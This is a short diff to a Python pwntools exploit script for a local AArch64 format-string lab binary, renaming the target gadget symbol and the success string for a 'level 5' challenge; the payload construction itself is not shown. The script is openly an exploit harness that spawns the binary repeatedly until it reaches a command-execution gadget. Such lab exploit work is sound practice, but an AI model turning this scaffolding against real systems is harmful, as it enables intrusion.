@@ -4,7 +4,7 @@ from .common import *  # noqa: F401,F403
 
 def run_level5() -> bool:
     elf = ELF("./hello_aarch64_fmt", checksec=False)
-    win_off = elf.symbols["gadget_exec_cmd"]
+    win_off = elf.symbols["gadget_exec_cmd_lv5"]
 
     for attempt in range(1, 31):
         io = process("./hello_aarch64_fmt")
@@ -24,7 +24,7 @@ def run_level5() -> bool:
         io.shutdown("send")
         out = io.recvall(timeout=5).decode(errors="replace")
         print(out[-300:])
-        return "PWNED_AARCH64" in out
+        return "PWNED_AARCH64_LV5" in out
     return False
 
 
